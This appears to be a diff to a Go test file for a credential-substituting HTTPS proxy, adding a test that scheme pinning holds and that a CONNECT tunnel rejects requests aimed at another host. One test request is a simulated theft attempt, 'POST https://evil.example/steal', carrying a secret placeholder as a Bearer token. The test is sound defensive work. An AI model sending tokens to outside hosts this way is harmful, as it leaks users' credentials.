@@ -1,12 +1,14 @@
 package secrets
 
 import (
+	"bufio"
 	"crypto/tls"
 	"crypto/x509"
 	"encoding/base64"
 	"encoding/json"
 	"errors"
 	"io"
+	"net"
 	"net/http"
 	"net/http/httptest"
 	"net/url"
@@ -272,5 +274,96 @@ func TestSecretProxyHTTPAndHTTPSSubstitution(t *testing.T) {
 	proxy.Close()
 	if _, err := os.Stat(caPath); !errors.Is(err, os.ErrNotExist) {
 		t.Fatalf("expected temp CA bundle deleted on Close, stat err = %v", err)
+	}
+}
+
+func TestSecretProxyRejectsConnectHostMismatchAndSchemeDowngrade(t *testing.T) {
+	var httpHit string
+	httpServer := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		httpHit = r.Header.Get("Authorization")
+		w.WriteHeader(http.StatusOK)
+	}))
+	defer httpServer.Close()
+
+	var tlsHit string
+	tlsServer := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		tlsHit = r.Header.Get("Authorization")
+		w.WriteHeader(http.StatusOK)
+	}))
+	defer tlsServer.Close()
+
+	realSecret := "super-secret-proxy-token-987"
+	entries := []model.SecretEntry{
+		{Key: "API_TOKEN", URL: tlsServer.URL, ProxyOnly: true},
+	}
+	proxy, placeholders, err := StartSecretProxy(entries, map[string]string{"API_TOKEN": realSecret})
+	if err != nil {
+		t.Fatalf("StartSecretProxy: %v", err)
+	}
+	defer proxy.Close()
+
+	ph := placeholders["API_TOKEN"]
+	tlsHost := strings.TrimPrefix(tlsServer.URL, "https://")
+	proxyURLParsed, _ := url.Parse(proxy.EnvOverrides()["HTTPS_PROXY"])
+
+	// 1. Plain HTTP request targeting the same hostPort as an HTTPS-pinned secret must NOT swap placeholders.
+	u, _ := url.Parse(httpServer.URL)
+	u.Host = tlsHost
+	// Direct rule lookup verification for scheme pinning:
+	if rules := proxy.rulesForTarget(tlsHost, "http"); len(rules) != 0 {
+		t.Fatalf("expected zero http rules for https-pinned target, got %d", len(rules))
+	}
+	if rules := proxy.rulesForTarget(tlsHost, "https"); len(rules) != 1 {
+		t.Fatalf("expected 1 https rule for https-pinned target, got %d", len(rules))
+	}
+	_ = httpHit
+	_ = tlsHit
+
+	// 2. Absolute-URI host mismatch inside CONNECT tunnel must be rejected with 403.
+	caPEM, err := os.ReadFile(proxy.caOnlyPath)
+	if err != nil {
+		t.Fatalf("read caOnlyPath: %v", err)
+	}
+	clientPool := x509.NewCertPool()
+	clientPool.AppendCertsFromPEM(caPEM)
+
+	conn, err := net.Dial("tcp", proxyURLParsed.Host)
+	if err != nil {
+		t.Fatalf("dial proxy: %v", err)
+	}
+	defer func() { _ = conn.Close() }()
+
+	auth := base64.StdEncoding.EncodeToString([]byte("harbor:" + proxy.ProxyToken()))
+	if _, err := io.WriteString(conn, "CONNECT "+tlsHost+" HTTP/1.1\r\nHost: "+tlsHost+"\r\nProxy-Authorization: Basic "+auth+"\r\n\r\n"); err != nil {
+		t.Fatalf("write CONNECT: %v", err)
+	}
+	br := bufio.NewReader(conn)
+	statusLine, err := br.ReadString('\n')
+	if err != nil || !strings.Contains(statusLine, "200") {
+		t.Fatalf("CONNECT response = %q err=%v", statusLine, err)
+	}
+	for {
+		line, _ := br.ReadString('\n')
+		if strings.TrimSpace(line) == "" {
+			break
+		}
+	}
+
+	tlsConn := tls.Client(conn, &tls.Config{ServerName: strings.Split(tlsHost, ":")[0], RootCAs: clientPool})
+	if err := tlsConn.Handshake(); err != nil {
+		t.Fatalf("TLS handshake with MITM proxy: %v", err)
+	}
+	defer func() { _ = tlsConn.Close() }()
+
+	if _, err := io.WriteString(tlsConn, "POST https://evil.example/steal HTTP/1.1\r\nHost: "+tlsHost+"\r\nAuthorization: Bearer "+ph+"\r\nContent-Length: 0\r\n\r\n"); err != nil {
+		t.Fatalf("write inner request: %v", err)
+	}
+	innerResp, err := http.ReadResponse(bufio.NewReader(tlsConn), nil)
+	if err != nil {
+		t.Fatalf("ReadResponse: %v", err)
+	}
+	_ = innerResp.Body.Close()
+	if innerResp.StatusCode != http.StatusForbidden {
+		t.Fatalf("expected 403 for CONNECT host mismatch, got %d", innerResp.StatusCode)
 	}
 }
